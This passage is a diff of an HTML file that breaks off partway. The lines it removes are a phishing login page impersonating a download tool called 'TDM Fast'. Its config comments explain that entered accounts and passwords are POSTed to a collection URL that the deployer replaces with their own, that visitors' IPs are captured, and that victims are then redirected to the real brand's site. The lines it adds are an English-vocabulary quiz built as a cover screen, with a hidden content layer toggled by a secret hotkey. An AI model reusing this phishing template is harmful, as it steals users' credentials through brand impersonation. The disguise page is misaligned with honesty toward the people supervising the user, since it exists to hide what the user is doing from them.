@@ -3,681 +3,683 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="referrer" content="no-referrer">
-<title>TDM Fast 账户登录</title>
-<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'><rect width='64' height='64' rx='14' fill='%233b6cf6'/><path d='M32 12v22m-9-9 9 9 9-9M18 46h28' stroke='white' stroke-width='5' stroke-linecap='round' stroke-linejoin='round' fill='none'/></svg>">
+<title>英语词汇能力测试 - 在线练习</title>
 <style>
-  :root{
-    --brand:#3b6cf6;
-    --brand-2:#7a4df5;
-    --ink:#1b2340;
-    --muted:#6b7490;
-    --line:#e2e6f0;
-    --bg:#f4f6fb;
-  }
-  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  html,body{height:100%}
-  body{
-    margin:0;
-    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",sans-serif;
-    color:var(--ink);background:var(--bg);-webkit-font-smoothing:antialiased;
-  }
-  button{font-family:inherit}
-  a{text-decoration:none}
-  .hidden{display:none!important}
+  * { margin: 0; padding: 0; box-sizing: border-box; }
 
-  .stage{min-height:100vh;display:grid;grid-template-columns:1.02fr 1fr}
+  html, body {
+    height: 100%;
+    overflow: hidden;
+    font-family: -apple-system, "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif;
+    -webkit-font-smoothing: antialiased;
+  }
 
-  /* ---------- 左侧品牌视觉 ---------- */
-  .visual{
-    position:relative;overflow:hidden;display:flex;flex-direction:column;justify-content:space-between;
-    padding:44px 52px 34px;color:#fff;
-    background:linear-gradient(145deg,#141c56 0%,#2743c4 52%,#6d3df0 100%);
+  /* ============================================================
+     真实内容层（默认隐藏）
+     ============================================================ */
+  #real {
+    display: none;
+    width: 100%; height: 100%;
+    background: #161821;
+    color: #d7dbe8;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 18px;
+    padding: 24px;
+    text-align: center;
   }
-  .visual::after{
-    content:"";position:absolute;inset:0;pointer-events:none;
-    background-image:linear-gradient(rgba(255,255,255,.05) 1px,transparent 1px),
-                     linear-gradient(90deg,rgba(255,255,255,.05) 1px,transparent 1px);
-    background-size:56px 56px;
-    -webkit-mask-image:radial-gradient(70% 70% at 42% 42%,#000 25%,transparent 100%);
-    mask-image:radial-gradient(70% 70% at 42% 42%,#000 25%,transparent 100%);
+  #real h1 {
+    font-size: 22px;
+    font-weight: 500;
+    color: #7aa2ff;
+    letter-spacing: 1px;
   }
-  .blob{position:absolute;border-radius:50%;filter:blur(70px);opacity:.55;pointer-events:none}
-  .blob.b1{width:420px;height:420px;background:#4f7cff;top:-120px;right:-100px}
-  .blob.b2{width:360px;height:360px;background:#b06cff;bottom:-140px;left:-80px;opacity:.45}
+  #real .real-box {
+    width: min(820px, 88vw);
+    height: min(380px, 46vh);
+    border: 2px dashed #333a4d;
+    border-radius: 14px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-direction: column;
+    gap: 10px;
+    color: #5b6478;
+    font-size: 14px;
+    line-height: 1.9;
+  }
+  #real p { color: #4e5669; font-size: 12.5px; }
 
-  .brand{display:flex;align-items:center;gap:12px;position:relative;z-index:1}
-  .logo{
-    width:46px;height:46px;border-radius:13px;flex:0 0 46px;
-    background:linear-gradient(135deg,#fff,#dfe8ff);
-    display:grid;place-items:center;box-shadow:0 8px 20px rgba(0,0,0,.25);
-  }
-  .logo svg{width:25px;height:25px;color:#3b57e8}
-  .brand b{font-size:21px;letter-spacing:.4px;font-weight:700}
-  .brand small{display:block;font-size:11px;font-weight:400;opacity:.66;letter-spacing:2.5px;margin-top:3px}
+  body.real-mode #quiz { display: none; }
+  body.real-mode #real { display: flex; }
 
-  .pitch{position:relative;z-index:1;max-width:480px}
-  .pitch h1{margin:0 0 18px;font-size:46px;line-height:1.16;letter-spacing:.5px;font-weight:800}
-  .pitch h1 em{
-    font-style:normal;
-    background:linear-gradient(90deg,#9fc0ff,#e3d1ff);
-    -webkit-background-clip:text;background-clip:text;color:transparent;
+  /* ============================================================
+     伪装层：英语词汇测试
+     ============================================================ */
+  #quiz {
+    height: 100%;
+    display: flex;
+    flex-direction: column;
+    background: linear-gradient(160deg, #eef5fc 0%, #e6eefa 55%, #eaf3ff 100%);
   }
-  .pitch p{margin:0 0 28px;font-size:15px;line-height:1.85;opacity:.76}
-  .perks{list-style:none;margin:0;padding:0;display:grid;gap:14px}
-  .perks li{display:flex;align-items:center;gap:12px;font-size:14px;opacity:.92}
-  .perks .tick{
-    width:22px;height:22px;flex:0 0 22px;border-radius:50%;
-    background:rgba(255,255,255,.16);display:grid;place-items:center;
-  }
-  .perks .tick svg{width:11px;height:11px}
-  .stats{display:flex;gap:38px;margin-top:38px}
-  .stats b{display:block;font-size:24px;font-weight:800;letter-spacing:.5px}
-  .stats span{font-size:12px;opacity:.58;letter-spacing:1px}
-  .copy{position:relative;z-index:1;font-size:12px;opacity:.48;letter-spacing:.5px}
 
-  /* ---------- 右侧登录区 ---------- */
-  .panel{
-    position:relative;display:flex;flex-direction:column;align-items:center;justify-content:center;
-    padding:48px 32px;
-    background:radial-gradient(900px 520px at 85% -10%,#e6ebff 0%,rgba(230,235,255,0) 60%),var(--bg);
+  /* ---------- 顶部栏 ---------- */
+  .q-header {
+    height: 64px;
+    flex-shrink: 0;
+    background: #fff;
+    border-bottom: 1px solid #e3e9f2;
+    box-shadow: 0 1px 4px rgba(30, 60, 110, .05);
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    padding: 0 26px;
   }
-  .m-brand{display:none;align-items:center;gap:10px;margin-bottom:22px}
-  .m-brand .logo{width:40px;height:40px;flex:0 0 40px;border-radius:11px;background:linear-gradient(135deg,#3b6cf6,#7a4df5);box-shadow:0 8px 18px -8px rgba(59,108,246,.7)}
-  .m-brand .logo svg{color:#fff;width:22px;height:22px}
-  .m-brand b{font-size:18px;letter-spacing:.3px}
 
-  .card{
-    width:100%;max-width:430px;background:#fff;border:1px solid #edf0f7;border-radius:22px;
-    padding:38px 36px 30px;box-shadow:0 30px 60px -30px rgba(27,35,64,.22);
-    animation:rise .5s ease both;
+  .q-logo {
+    width: 36px; height: 36px;
+    flex-shrink: 0;
+    border-radius: 10px;
+    background: linear-gradient(135deg, #3b82f6, #06b6d4);
+    color: #fff;
+    font-size: 14px;
+    font-weight: 700;
+    letter-spacing: .5px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 3px 10px rgba(59, 130, 246, .28);
   }
-  .card h2{margin:0 0 8px;font-size:26px;letter-spacing:.5px}
-  .card .sub{margin:0;font-size:14px;color:var(--muted)}
 
-  .tabs{display:flex;background:#eef1f7;border-radius:12px;padding:4px;margin:24px 0 22px}
-  .tab{
-    flex:1;border:0;background:transparent;padding:9px 0;border-radius:9px;
-    font-size:14px;color:#5a6480;cursor:pointer;transition:.2s;
+  .q-brand h1 {
+    font-size: 16px;
+    font-weight: 600;
+    color: #1e2b3f;
+    letter-spacing: .3px;
   }
-  .tab.active{background:#fff;color:var(--ink);font-weight:600;box-shadow:0 2px 8px rgba(30,45,100,.10)}
-
-  .field{margin-bottom:14px}
-  .field label{
-    display:flex;align-items:center;justify-content:space-between;
-    font-size:13px;font-weight:600;color:#3a435e;margin-bottom:8px;
+  .q-brand p {
+    font-size: 11.5px;
+    color: #8f9cb3;
+    margin-top: 2px;
+    letter-spacing: .2px;
   }
-  .input-wrap{
-    position:relative;display:flex;align-items:center;
-    border:1.5px solid var(--line);border-radius:12px;background:#fbfcfe;transition:.2s;
+
+  .q-timer {
+    margin-left: auto;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    font-size: 13px;
+    font-variant-numeric: tabular-nums;
+    color: #5b6b82;
+    background: #f2f6fc;
+    border: 1px solid #e6eef9;
+    padding: 6px 13px;
+    border-radius: 20px;
   }
-  .input-wrap:focus-within{border-color:var(--brand);box-shadow:0 0 0 4px rgba(59,108,246,.12);background:#fff}
-  .input-wrap.invalid{border-color:#e5484d;box-shadow:0 0 0 4px rgba(229,72,77,.10)}
-  .input-wrap .icon{position:absolute;left:14px;width:18px;height:18px;color:#9aa3b8;pointer-events:none}
-  .input-wrap input{
-    width:100%;height:48px;border:0;background:transparent;outline:none;
-    padding:0 14px 0 42px;font-size:15px;color:var(--ink);
-    font-family:inherit;
+
+  /* 隐藏切换热区：右上角的小圆点 */
+  #toggle-dot {
+    width: 10px; height: 10px;
+    flex-shrink: 0;
+    border-radius: 50%;
+    background: #e4ebf5;
+    cursor: pointer;
+    transition: background .2s;
   }
-  .input-wrap input::placeholder{color:#a6aec2}
-  #password{padding-right:48px}
-  .input-wrap input:-webkit-autofill{
-    -webkit-box-shadow:0 0 0 1000px #fff inset;
-    -webkit-text-fill-color:var(--ink);
-    transition:background-color 99999s;
+  #toggle-dot:hover { background: #c2d5ee; }
+
+  /* ---------- 主区域 ---------- */
+  .q-main {
+    flex: 1;
+    overflow-y: auto;
+    display: flex;
+    justify-content: center;
+    padding: 26px 20px 44px;
   }
-  .eye{
-    position:absolute;right:6px;top:50%;transform:translateY(-50%);
-    width:36px;height:36px;border:0;background:transparent;border-radius:50%;
-    display:grid;place-items:center;color:#9aa3b8;cursor:pointer;transition:.2s;
+
+  .q-card {
+    width: min(780px, 100%);
+    min-height: 430px;
+    background: #fff;
+    border-radius: 16px;
+    box-shadow: 0 8px 30px rgba(35, 70, 120, .08);
+    padding: 30px 38px 26px;
+    display: flex;
+    flex-direction: column;
   }
-  .eye:hover{background:#f1f4fa;color:var(--ink)}
-  .eye svg{width:19px;height:19px}
 
-  .err{color:#e5484d;font-size:12.5px;line-height:1.4;margin:6px 0 0;min-height:0;display:none}
-  .err.show{display:block}
-
-  .row-between{display:flex;align-items:center;justify-content:space-between;margin:4px 0 18px;font-size:13px;color:var(--muted)}
-  .row-between label{display:flex;align-items:center;gap:8px;cursor:pointer}
-  input[type=checkbox]{width:16px;height:16px;accent-color:var(--brand);vertical-align:-2px;cursor:pointer}
-  .forgot{font-size:12.5px;color:var(--brand);font-weight:500}
-  .forgot:hover{text-decoration:underline}
-
-  .submit{
-    position:relative;width:100%;height:48px;border:0;border-radius:12px;cursor:pointer;
-    color:#fff;font-size:15.5px;font-weight:600;letter-spacing:2px;
-    background:linear-gradient(120deg,#3b6cf6,#6f4bf2);
-    box-shadow:0 12px 24px -10px rgba(59,108,246,.55);
-    transition:.2s;
+  /* 进度条 */
+  .q-progress-row {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin-bottom: 22px;
   }
-  .submit:hover{transform:translateY(-1px);box-shadow:0 16px 30px -12px rgba(59,108,246,.62)}
-  .submit:active{transform:translateY(0)}
-  .submit:disabled{opacity:.88;cursor:default;transform:none}
-  .spinner{
-    display:none;width:17px;height:17px;border:2px solid rgba(255,255,255,.45);
-    border-top-color:#fff;border-radius:50%;vertical-align:-3px;margin-right:8px;
-    animation:spin .7s linear infinite;
+  .q-progress-track {
+    flex: 1;
+    height: 8px;
+    background: #e8eef7;
+    border-radius: 4px;
+    overflow: hidden;
   }
-  .submit.loading .spinner{display:inline-block}
-
-  .hp{position:absolute!important;left:-9999px!important;top:0;width:1px;height:1px;overflow:hidden;opacity:0;pointer-events:none}
-
-  .divider{display:flex;align-items:center;gap:12px;color:#9aa3b8;font-size:12px;margin:22px 0 16px}
-  .divider::before,.divider::after{content:"";flex:1;height:1px;background:#eef1f7}
-
-  .socials{display:flex;justify-content:center;gap:16px}
-  .social{
-    width:46px;height:46px;border-radius:50%;border:1.5px solid var(--line);background:#fff;
-    display:grid;place-items:center;cursor:pointer;transition:.2s;
+  .q-progress-fill {
+    height: 100%;
+    width: 0;
+    border-radius: 4px;
+    background: linear-gradient(90deg, #3b82f6, #06b6d4);
+    transition: width .35s ease;
   }
-  .social:hover{border-color:#c9d4f5;box-shadow:0 6px 14px -6px rgba(59,108,246,.35);transform:translateY(-1px)}
-  .social svg{width:21px;height:21px}
-  .social .qq{font-weight:800;font-size:14px;color:#12b7f5;letter-spacing:.5px}
-
-  .signup{margin:20px 0 0;text-align:center;font-size:13.5px;color:var(--muted)}
-  .signup a{color:var(--brand);font-weight:600}
-  .signup a:hover{text-decoration:underline}
-
-  .legal{margin-top:22px;font-size:12px;color:#98a0b3;text-align:center;max-width:430px;line-height:1.8}
-  .legal a{color:#7c86a0}
-  .legal a:hover{color:var(--brand)}
-
-  /* ---------- 扫码面板 ---------- */
-  .qr-pane{text-align:center;padding:4px 0 2px}
-  .qr-box{display:inline-block;padding:10px;border:1px solid #eef1f7;border-radius:14px;background:#fff}
-  #qrCanvas{display:block;border-radius:6px}
-  .qr-tip{margin:14px 0 10px;font-size:13.5px;color:var(--muted)}
-  .qr-tip b{color:var(--ink)}
-  .link{background:none;border:0;color:var(--brand);font-size:13px;cursor:pointer;padding:4px}
-  .link:hover{text-decoration:underline}
-
-  /* ---------- 提示 ---------- */
-  .toast{
-    position:fixed;left:50%;bottom:36px;z-index:99;
-    transform:translateX(-50%) translateY(16px);
-    background:#1d2540;color:#fff;padding:10px 18px;border-radius:10px;
-    font-size:13.5px;letter-spacing:.3px;opacity:0;pointer-events:none;
-    transition:.25s;box-shadow:0 10px 30px -8px rgba(0,0,0,.4);
-    max-width:86vw;
+  .q-progress-text {
+    font-size: 13px;
+    color: #7b8aa3;
+    white-space: nowrap;
+    font-variant-numeric: tabular-nums;
   }
-  .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
 
-  @keyframes spin{to{transform:rotate(360deg)}}
-  @keyframes rise{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}
-  @keyframes shake{
-    10%,90%{transform:translateX(-1px)}
-    20%,80%{transform:translateX(2px)}
-    30%,50%,70%{transform:translateX(-4px)}
-    40%,60%{transform:translateX(4px)}
+  /* 题型标签 */
+  .q-type {
+    align-self: flex-start;
+    font-size: 12px;
+    color: #2563eb;
+    background: #eaf2ff;
+    border: 1px solid #dbe8ff;
+    padding: 3px 11px;
+    border-radius: 20px;
+    margin-bottom: 14px;
+    letter-spacing: .3px;
   }
-  .shake{animation:shake .45s cubic-bezier(.36,.07,.19,.97)}
 
-  @media (max-width:980px){
-    .stage{grid-template-columns:1fr}
-    .visual{display:none}
-    .panel{justify-content:flex-start;padding:38px 18px 40px}
-    .m-brand{display:flex}
-    .card{padding:30px 22px 26px;border-radius:18px}
-    .card h2{font-size:23px}
-    .legal{margin-top:18px}
+  /* 题干 */
+  .q-stem {
+    font-size: 19px;
+    line-height: 1.75;
+    color: #1e2b3f;
+    font-weight: 500;
+    margin-bottom: 22px;
   }
-  @media (max-width:380px){
-    .socials{gap:12px}
-    .social{width:42px;height:42px}
+
+  /* 选项 */
+  .q-options {
+    display: flex;
+    flex-direction: column;
+    gap: 12px;
   }
-  @media (prefers-reduced-motion:reduce){
-    *{animation-duration:.01ms!important;transition-duration:.01ms!important}
+  .q-option {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    padding: 15px 18px;
+    background: #fbfdff;
+    border: 1.5px solid #e2e9f3;
+    border-radius: 10px;
+    font-size: 15px;
+    color: #2a3a52;
+    cursor: pointer;
+    user-select: none;
+    transition: border-color .18s, background .18s, transform .18s;
+  }
+  .q-option:hover {
+    border-color: #9dc2ff;
+    background: #f5f9ff;
+    transform: translateY(-1px);
+  }
+  .q-key {
+    width: 26px; height: 26px;
+    flex-shrink: 0;
+    border-radius: 50%;
+    background: #eef3fb;
+    color: #6b7d99;
+    font-size: 13px;
+    font-weight: 600;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    transition: all .18s;
+  }
+
+  .q-option.locked { pointer-events: none; }
+  .q-option.dim { opacity: .5; }
+  .q-option.correct {
+    border-color: #34c759;
+    background: #f1fbf4;
+  }
+  .q-option.correct .q-key { background: #34c759; color: #fff; }
+  .q-option.wrong {
+    border-color: #ff4d4f;
+    background: #fff4f4;
+  }
+  .q-option.wrong .q-key { background: #ff4d4f; color: #fff; }
+
+  /* 解析 */
+  .q-explain {
+    display: none;
+    margin-top: 18px;
+    padding: 14px 16px;
+    background: #f6f9ff;
+    border-left: 3px solid #3b82f6;
+    border-radius: 6px;
+    font-size: 13.5px;
+    line-height: 1.75;
+    color: #4a5a72;
+  }
+  .q-explain.show { display: block; }
+
+  /* 底部按钮 */
+  .q-foot {
+    margin-top: auto;
+    padding-top: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+
+  .btn {
+    border: none;
+    border-radius: 9px;
+    padding: 11px 26px;
+    font-size: 14.5px;
+    font-family: inherit;
+    cursor: pointer;
+    transition: all .2s;
+    letter-spacing: .3px;
+  }
+  .btn-primary {
+    background: linear-gradient(135deg, #3b82f6, #2f6fe4);
+    color: #fff;
+    box-shadow: 0 4px 12px rgba(59, 130, 246, .3);
+  }
+  .btn-primary:hover:not(:disabled) {
+    transform: translateY(-1px);
+    box-shadow: 0 6px 16px rgba(59, 130, 246, .38);
+  }
+  .btn-primary:disabled {
+    background: #c8d5e9;
+    box-shadow: none;
+    cursor: not-allowed;
+  }
+  .btn-ghost {
+    background: #fff;
+    color: #5b6b82;
+    border: 1.5px solid #dde6f2;
+  }
+  .btn-ghost:hover:not(:disabled) {
+    border-color: #b9cdea;
+    color: #2f6fe4;
+  }
+  .btn-ghost:disabled {
+    color: #c6d1e0;
+    border-color: #edf2f9;
+    cursor: not-allowed;
+  }
+
+  /* ---------- 成绩页 ---------- */
+  .q-result {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    padding: 10px 0;
+  }
+  .q-result-badge {
+    width: 58px; height: 58px;
+    border-radius: 50%;
+    background: linear-gradient(135deg, #34d399, #06b6d4);
+    color: #fff;
+    font-size: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 14px;
+    box-shadow: 0 6px 18px rgba(6, 182, 212, .3);
+  }
+  .q-result-title {
+    font-size: 17px;
+    font-weight: 600;
+    color: #1e2b3f;
+    margin-bottom: 6px;
+  }
+  .q-score {
+    font-size: 54px;
+    font-weight: 700;
+    line-height: 1.15;
+    color: #2f6fe4;
+    font-variant-numeric: tabular-nums;
+  }
+  .q-score span {
+    font-size: 22px;
+    color: #a9b8cf;
+    font-weight: 500;
+  }
+  .q-result-sub {
+    margin-top: 6px;
+    font-size: 13.5px;
+    color: #7b8aa3;
+  }
+  .q-result-tip {
+    margin: 16px 0 24px;
+    font-size: 13.5px;
+    color: #5b6b82;
+    background: #f4f8ff;
+    border-radius: 8px;
+    padding: 10px 20px;
+    max-width: 460px;
+    line-height: 1.7;
+  }
+
+  /* 滚动条 */
+  .q-main::-webkit-scrollbar { width: 10px; }
+  .q-main::-webkit-scrollbar-track { background: transparent; }
+  .q-main::-webkit-scrollbar-thumb {
+    background: #cfdcee;
+    border-radius: 5px;
+    border: 2px solid transparent;
+    background-clip: padding-box;
+  }
+
+  /* 移动端适配 */
+  @media (max-width: 640px) {
+    .q-header { height: 58px; padding: 0 14px; gap: 10px; }
+    .q-brand h1 { font-size: 14.5px; }
+    .q-brand p { display: none; }
+    .q-timer { padding: 5px 10px; font-size: 12px; }
+    .q-main { padding: 16px 12px 30px; }
+    .q-card { padding: 22px 18px 20px; min-height: 380px; }
+    .q-stem { font-size: 17px; }
+    .q-option { padding: 13px 14px; font-size: 14.5px; gap: 11px; }
+    .btn { padding: 10px 18px; font-size: 14px; }
   }
 </style>
 </head>
 <body>
-<div class="stage">
 
-  <!-- 左侧品牌视觉 -->
-  <aside class="visual">
-    <div class="blob b1"></div>
-    <div class="blob b2"></div>
-
-    <div class="brand">
-      <span class="logo">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M12 3v11"/><path d="m7 10 5 5 5-5"/><path d="M4 19h16"/>
-        </svg>
-      </span>
-      <span>
-        <b>TDM Fast</b>
-        <small>极速下载器</small>
-      </span>
-    </div>
-
-    <div class="pitch">
-      <h1>极速下载<br><em>快人一步</em></h1>
-      <p>多线程加速引擎，让每一次下载都跑满带宽。登录后自动同步你的任务列表、下载历史与会员权益。</p>
-      <ul class="perks">
-        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>多线程加速，带宽利用率提升 300%</li>
-        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>支持 HTTP / FTP / 磁力 / 视频嗅探</li>
-        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>跨设备云同步，登录即恢复全部任务</li>
-      </ul>
-      <div class="stats">
-        <div><b>1200万+</b><span>注册用户</span></div>
-        <div><b>8.6亿</b><span>每日下载任务</span></div>
-        <div><b>99.99%</b><span>服务可用性</span></div>
-      </div>
-    </div>
-
-    <div class="copy">© 2026 TDM Fast Ltd. 保留所有权利</div>
-  </aside>
-
-  <!-- 右侧登录表单 -->
-  <main class="panel">
-    <div class="m-brand">
-      <span class="logo">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M12 3v11"/><path d="m7 10 5 5 5-5"/><path d="M4 19h16"/>
-        </svg>
-      </span>
-      <b>TDM Fast</b>
-    </div>
-
-    <div class="card">
-      <h2>欢迎回来</h2>
-      <p class="sub">登录 TDM Fast 账户，继续你的下载任务</p>
-
-      <div class="tabs" role="tablist">
-        <button type="button" class="tab active" data-tab="pwd" role="tab">密码登录</button>
-        <button type="button" class="tab" data-tab="qr" role="tab">扫码登录</button>
-      </div>
-
-      <!-- 密码登录 -->
-      <div id="pwdPane">
-        <form id="loginForm" novalidate>
-          <div class="field">
-            <label for="account">邮箱 / 手机号</label>
-            <div class="input-wrap" id="accountWrap">
-              <span class="icon">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-                  <rect x="3" y="5" width="18" height="14" rx="2.5"/>
-                  <path d="m3.5 7 8.5 6 8.5-6"/>
-                </svg>
-              </span>
-              <input id="account" name="account" type="text" placeholder="请输入邮箱或手机号" autocomplete="username" spellcheck="false">
-            </div>
-            <p class="err" id="accountErr" aria-live="polite"></p>
-          </div>
-
-          <div class="field">
-            <label for="password">密码 <a href="#" class="forgot" data-toast="密码找回功能暂不可用，请稍后再试">忘记密码？</a></label>
-            <div class="input-wrap" id="passwordWrap">
-              <span class="icon">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-                  <rect x="4" y="10" width="16" height="11" rx="2.5"/>
-                  <path d="M8 10V7a4 4 0 0 1 8 0v3"/>
-                </svg>
-              </span>
-              <input id="password" name="password" type="password" placeholder="请输入登录密码" autocomplete="current-password">
-              <button type="button" class="eye" id="eyeBtn" aria-label="显示密码"></button>
-            </div>
-            <p class="err" id="passwordErr" aria-live="polite"></p>
-          </div>
-
-          <div class="row-between">
-            <label><input type="checkbox" id="remember" checked>记住我（30 天内免登录）</label>
-          </div>
-
-          <button type="submit" class="submit" id="submitBtn">
-            <span class="spinner"></span><span class="btn-text">登 录</span>
-          </button>
-
-          <!-- 蜜罐字段：正常用户不可见，机器人填写后会被静默丢弃 -->
-          <div class="hp">
-            <input type="text" id="hpField" name="nickname" tabindex="-1" autocomplete="off" aria-hidden="true">
-          </div>
-        </form>
-      </div>
-
-      <!-- 扫码登录 -->
-      <div class="qr-pane hidden" id="qrPane">
-        <div class="qr-box"><canvas id="qrCanvas" width="180" height="180"></canvas></div>
-        <p class="qr-tip">打开 <b>TDM Fast</b> App 扫一扫登录</p>
-        <button type="button" class="link" id="qrRefresh">二维码已失效？点击刷新</button>
-      </div>
-
-      <div class="divider">或通过以下方式登录</div>
-
-      <div class="socials">
-        <button type="button" class="social" aria-label="微信登录" data-social="微信">
-          <svg viewBox="0 0 24 24" fill="none" stroke="#09b83e" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M9.2 4.2C5.8 4.2 3 6.5 3 9.4c0 1.6.9 3 2.3 4l-.6 1.9 2.2-1.1c.7.2 1.5.3 2.3.3"/>
-            <path d="M21 14.4c0-2.5-2.4-4.6-5.3-4.6s-5.3 2.1-5.3 4.6 2.4 4.6 5.3 4.6c.6 0 1.2-.1 1.8-.3l1.9.9-.5-1.6c1.3-.9 2.1-2.2 2.1-3.6Z"/>
-          </svg>
-        </button>
-        <button type="button" class="social" aria-label="QQ 登录" data-social="QQ">
-          <span class="qq">QQ</span>
-        </button>
-        <button type="button" class="social" aria-label="邮箱验证码登录" data-social="邮箱验证码">
-          <svg viewBox="0 0 24 24" fill="none" stroke="#3b6cf6" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round">
-            <rect x="3" y="5" width="18" height="14" rx="2.5"/>
-            <path d="m3.5 7 8.5 6 8.5-6"/>
-          </svg>
-        </button>
-      </div>
-
-      <p class="signup">还没有 TDM Fast 账户？<a href="#" data-toast="注册通道维护中，请稍后再试">立即注册</a></p>
-    </div>
-
-    <p class="legal">登录即代表你同意 <a href="#" data-toast="《用户协议》暂时无法打开">《用户协议》</a> 与 <a href="#" data-toast="《隐私政策》暂时无法打开">《隐私政策》</a></p>
-  </main>
+<!-- ==================== 真实内容层（默认隐藏） ==================== -->
+<div id="real">
+  <h1>这里是你的真实页面</h1>
+  <div class="real-box">
+    <div>把这里换成你想看的任何内容</div>
+    <div style="font-size:12.5px;">视频 / 游戏 / 网页 iframe / 小说 ……</div>
+  </div>
+  <p>按 Ctrl + Shift + H 切回英语测试界面</p>
 </div>
 
-<div class="toast" id="toast" role="status"></div>
+<!-- ==================== 伪装层：英语词汇能力测试 ==================== -->
+<div id="quiz">
+
+  <header class="q-header">
+    <div class="q-logo">A+</div>
+    <div class="q-brand">
+      <h1>英语词汇能力测试</h1>
+      <p>Vocabulary Level Test · 在线练习卷</p>
+    </div>
+    <div class="q-timer">
+      <span>⏱</span>
+      <span id="timer">00:00</span>
+    </div>
+    <div id="toggle-dot" title=""></div>
+  </header>
+
+  <main class="q-main">
+    <div class="q-card" id="card"><!-- 由 JS 渲染 --></div>
+  </main>
+
+</div>
 
 <script>
-(function(){
+(function () {
   'use strict';
 
   /* ============================================================
-   * 配置区（部署前只需改这三项）
-   * collectUrl ：接收 POST 表单数据的收集接口（任意 HTTP(S) 地址均可）
-   * redirectUrl：提交“成功”后跳转的地址（建议填该品牌真实官网登录页）
-   * redirectDelay：跳转前停留毫秒数
-   * 说明：默认的 httpbin.org/post 仅用于联通性自测（只回显、不落库），
-   *       正式使用请替换成你自己的接口，例如 https://你的域名/collect.php
-   * ============================================================ */
-  var CONFIG = {
-    brand: 'TDM Fast',
-    collectUrl: 'https://httpbin.org/post',
-    redirectUrl: 'https://www.bing.com',
-    redirectDelay: 900,
-    ipApi: 'https://api.ipify.org?format=json',
-    ipTimeout: 1200
-  };
+     题库
+     ============================================================ */
+  var QUIZ = [
+    {
+      type: '词汇选择',
+      stem: 'The word "abundant" is closest in meaning to ______.',
+      options: ['scarce', 'plentiful', 'temporary', 'delicate'],
+      answer: 1,
+      explain: 'abundant 意为“丰富的、大量的”，与 plentiful（充足的）意思最接近。scarce 表示“稀缺的”，temporary 表示“暂时的”，delicate 表示“精致的、微妙的”。'
+    },
+    {
+      type: '语法填空',
+      stem: 'By the time we arrived at the station, the train ______.',
+      options: ['has left', 'had left', 'was leaving', 'would leave'],
+      answer: 1,
+      explain: '“by the time + 一般过去时”引导的时间状语从句中，主句表示“过去的过去”，应使用过去完成时 had left。'
+    },
+    {
+      type: '短语辨析',
+      stem: 'She ______ her mother in many ways — they both love reading and hate crowds.',
+      options: ['takes after', 'takes off', 'takes up', 'takes over'],
+      answer: 0,
+      explain: 'take after 意为“（在外貌或性格上）像某人”；take off 意为“起飞、脱下”；take up 意为“开始从事、占据”；take over 意为“接管”。'
+    },
+    {
+      type: '词汇选择',
+      stem: 'The company decided to ______ the new product launch until next spring.',
+      options: ['postpone', 'propose', 'preserve', 'predict'],
+      answer: 0,
+      explain: 'postpone 意为“推迟、延期”，符合语境。propose 意为“提议”，preserve 意为“保存”，predict 意为“预测”。'
+    },
+    {
+      type: '语法填空',
+      stem: 'If I ______ you, I would accept the offer without hesitation.',
+      options: ['am', 'was', 'were', 'be'],
+      answer: 2,
+      explain: '虚拟语气中，表示与现在事实相反的假设，从句用一般过去时，be 动词一律用 were。'
+    },
+    {
+      type: '词义匹配',
+      stem: 'Which word best describes someone who is "reluctant to spend money"?',
+      options: ['generous', 'frugal', 'ambitious', 'cautious'],
+      answer: 1,
+      explain: 'frugal 意为“节俭的、省吃俭用的”，与“不愿花钱”相符。generous 意为“慷慨的”，ambitious 意为“有雄心的”，cautious 意为“谨慎的”。'
+    },
+    {
+      type: '固定搭配',
+      stem: 'We are looking forward to ______ from you soon.',
+      options: ['hear', 'hearing', 'heard', 'be heard'],
+      answer: 1,
+      explain: 'look forward to 中的 to 是介词，后面应接名词或动名词，所以用 hearing。'
+    },
+    {
+      type: '词汇选择',
+      stem: "The scientist's theory was initially ______ by the academic community, but it later proved correct.",
+      options: ['rejected', 'accepted', 'ignored', 'welcomed'],
+      answer: 0,
